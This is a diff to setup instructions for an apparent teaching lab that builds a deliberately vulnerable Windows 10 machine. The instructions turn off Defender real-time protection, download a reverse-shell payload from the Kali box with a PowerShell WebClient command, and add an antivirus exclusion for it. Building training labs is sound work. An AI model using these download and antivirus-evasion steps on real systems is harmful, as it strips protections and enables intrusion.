@@ -26,9 +26,11 @@ For the next step of setting up the vulnerable server you will actually need to 
 
 This will create the reverse shell payload that the students will need to make to perform the exploit, but is is needed to set up the vulnerable windows 10 box because the file needs to be added to the exceptions list of Windows Defender Antivirus so it doesn't delete or quarantine the payload as soon as the attacker puts it on the vulnerable box or restarts it.
 
-By creating the payload in this directory it can be downloaded onto the windows machine. Back on the Windows 10 box open a command prompt and run the following command:
+By creating the payload in this directory it can be downloaded onto the windows machine. Back on the Windows 10 box open the Windows Security app and navigate to the Virus and Threat Protection page. Select the "Manage settings" link and set Real-time protection to Off. Then, open a command prompt and run the following command:
 
 `powershell -c "(new-object System.Net.WebClient).DownloadFile('http://(Kali Box's IP Address)/Wise.exe','C:\Program Files (x86)\Wise\Wise.exe')"`
+
+Back in the Windows Security App, scroll further down on the Virus & threat protection settings page until you get to Exclusions. Select "Add or remove exclusions" then "+ Add an exclusion" and navigate to "C:\Program Files (x86)\Wise\" and select Wise.exe. Now Windows security will not automatically delete this file when the attacker tries to put it on the Windows 10 box. Manually delete Wise.exe so it will not be there when the attacker attempts this exploit.
 
 
 
